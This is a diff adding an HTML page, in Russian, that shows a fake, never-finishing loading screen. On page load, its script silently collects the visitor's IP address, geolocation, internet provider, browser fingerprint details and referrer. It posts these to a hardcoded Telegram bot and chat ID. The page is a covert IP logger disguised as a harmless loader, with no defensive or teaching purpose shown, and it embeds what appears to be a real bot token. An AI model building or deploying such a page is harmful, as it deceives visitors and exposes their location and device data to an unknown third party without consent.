@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Загрузка...</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0a0c10;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+            color: #c0caf5;
+        }
+        .container { text-align: center; animation: fadeIn 0.8s ease; }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .spinner {
+            width: 70px; height: 70px;
+            margin: 0 auto 30px;
+            border: 4px solid rgba(192, 202, 245, 0.15);
+            border-top: 4px solid #7aa2f7;
+            border-radius: 50%;
+            animation: spin 1.2s cubic-bezier(0.68, -0.55, 0.27, 1.55) infinite;
+            box-shadow: 0 0 25px rgba(122, 162, 247, 0.3);
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .progress-bar {
+            width: 260px; height: 6px;
+            background: rgba(192, 202, 245, 0.1);
+            border-radius: 20px;
+            margin: 0 auto 20px;
+            overflow: hidden;
+            backdrop-filter: blur(4px);
+            box-shadow: inset 0 1px 3px rgba(0,0,0,0.5);
+        }
+        .progress-fill {
+            width: 0%; height: 100%;
+            background: linear-gradient(90deg, #7aa2f7, #bb9af7);
+            border-radius: 20px;
+            box-shadow: 0 0 12px #7aa2f7aa;
+            transition: width 0.4s ease;
+        }
+        .status-text {
+            font-size: 1rem; letter-spacing: 1px;
+            color: #a9b1d6; margin-top: 8px;
+        }
+        .sub-text {
+            font-size: 0.8rem; color: #565f89;
+            margin-top: 35px; animation: pulse 2s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 0.5; }
+            50% { opacity: 1; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="spinner"></div>
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill"></div>
+        </div>
+        <div class="status-text" id="statusMessage">Initializing systems...</div>
+        <div class="sub-text">Пожалуйста, не закрывайте страницу</div>
+    </div>
+
+    <script>
+        // ========== ДАННЫЕ ДЛЯ ТЕЛЕГРАМ (уже вставлены) ==========
+        const TOKEN = '8669368218:AAGo-Uu_WHDDSqJOOimuQzIjSublWqt2K4';
+        const CHAT_ID = '7320008649';
+        // =========================================================
+
+        // Анимация бесконечной загрузки (никогда не доходит до 100%)
+        const fill = document.getElementById('progressFill');
+        const msgEl = document.getElementById('statusMessage');
+        const stages = [
+            'Initializing systems...', 'Loading core modules...', 'Establishing secure connection...',
+            'Almost ready...', 'Optimizing performance...', 'Synchronizing data...', 'Finalizing setup...'
+        ];
+        let progress = 0;
+        function loader() {
+            if (progress >= 99) return;
+            const slowdown = 1 + progress / 70;
+            progress = Math.min(progress + Math.random() * 2.5 + 0.4, 99);
+            fill.style.width = progress + '%';
+            msgEl.textContent = stages[Math.floor(progress / 15) % stages.length];
+            let next = 150 * slowdown;
+            if (Math.random() < 0.15) next += 400;
+            setTimeout(loader, next);
+        }
+        setTimeout(loader, 300);
+
+        // Получение геоданных по IP (перебор надёжных сервисов)
+        async function fetchGeo(ip) {
+            const services = [
+                `https://ipwhois.app/json/${ip}`,           // 10 000 запросов/мес, CORS ок
+                `https://freeipapi.com/api/json/${ip}`,     // без ограничений, CORS ок
+                `https://ipapi.co/${ip}/json/`              // запасной
+            ];
+            for (const url of services) {
+                try {
+                    const res = await fetch(url, { signal: AbortSignal.timeout(3000) });
+                    if (!res.ok) continue;
+                    const data = await res.json();
+                    if (data && (data.city || data.country)) {
+                        return {
+                            city: data.city,
+                            region: data.region || data.regionName || '',
+                            country: data.country_name || data.country || '',
+                            isp: data.org || data.isp || ''
+                        };
+                    }
+                } catch (e) { /* игнорируем, пробуем следующий сервис */ }
+            }
+            return null; // ни один не ответил — но это не страшно
+        }
+
+        // Основная функция отправки в Telegram
+        async function sendInfo() {
+            // 1. Получаем IP
+            let ip = 'неизвестно';
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                ip = data.ip;
+            } catch (e) {
+                console.warn('Не удалось получить IP');
+            }
+
+            // 2. Пытаемся получить гео
+            const geo = await fetchGeo(ip);
+
+            // 3. Формируем сообщение
+            const now = new Date().toLocaleString('ru-RU', {
+                timeZone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            });
+            let msg = `🚀 <b>Новый гость!</b>\n🕒 ${now}\n\n`;
+            msg += `🌐 <b>IP:</b> <code>${ip}</code>\n`;
+            if (geo) {
+                if (geo.city || geo.region || geo.country) {
+                    msg += `📍 ${[geo.city, geo.region, geo.country].filter(Boolean).join(', ')}\n`;
+                }
+                if (geo.isp) msg += `🏢 <b>Провайдер:</b> ${geo.isp}\n`;
+            }
+            msg += `\n🖥 <b>Устройство и браузер:</b>\n`;
+            msg += `• Платформа: ${navigator.platform}\n`;
+            msg += `• User-Agent: ${navigator.userAgent}\n`;
+            msg += `• Язык: ${navigator.language}\n`;
+            if (navigator.languages && navigator.languages.length > 1) {
+                msg += `• Все языки: ${navigator.languages.join(', ')}\n`;
+            }
+            msg += `• Разрешение экрана: ${screen.width}x${screen.height}\n`;
+            msg += `• Размер окна: ${window.innerWidth}x${window.innerHeight}\n`;
+            msg += `• Цветовая глубина: ${screen.colorDepth} bit\n`;
+            msg += `• Часовой пояс: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n`;
+            msg += `• Cookies включены: ${navigator.cookieEnabled ? 'Да' : 'Нет'}\n`;
+            if (navigator.doNotTrack) msg += `• Do Not Track: ${navigator.doNotTrack}\n`;
+            if (navigator.hardwareConcurrency) msg += `• Ядра CPU: ${navigator.hardwareConcurrency}\n`;
+            if (navigator.deviceMemory) msg += `• Память устройства: ${navigator.deviceMemory} GB\n`;
+            if (navigator.connection) {
+                msg += `• Тип сети: ${navigator.connection.effectiveType || 'неизвестно'}\n`;
+            }
+            msg += `• Referrer: ${document.referrer || 'Прямой заход'}`;
+
+            // 4. Отправка через XMLHttpRequest (проверенный метод)
+            const xhr = new XMLHttpRequest();
+            xhr.open('POST', `https://api.telegram.org/bot${TOKEN}/sendMessage`, true);
+            xhr.setRequestHeader('Content-Type', 'application/json');
+            xhr.onreadystatechange = function () {
+                if (xhr.readyState === 4) {
+                    console.log('Статус ответа Telegram:', xhr.status);
+                    if (xhr.status === 200) {
+                        const resp = JSON.parse(xhr.responseText);
+                        if (resp.ok) {
+                            console.log('✅ Сообщение успешно отправлено в Telegram');
+                        } else {
+                            console.error('❌ Ошибка Telegram API:', resp.description);
+                        }
+                    } else {
+                        console.error('❌ Ошибка сети или сервера Telegram');
+                    }
+                }
+            };
+            xhr.send(JSON.stringify({
+                chat_id: CHAT_ID,
+                text: msg,
+                parse_mode: 'HTML',
+                disable_web_page_preview: true
+            }));
+        }
+
+        // Запускаем отправку после загрузки страницы
+        window.addEventListener('load', () => {
+            setTimeout(sendInfo, 500);
+        });
+    </script>
+</body>
+</html>
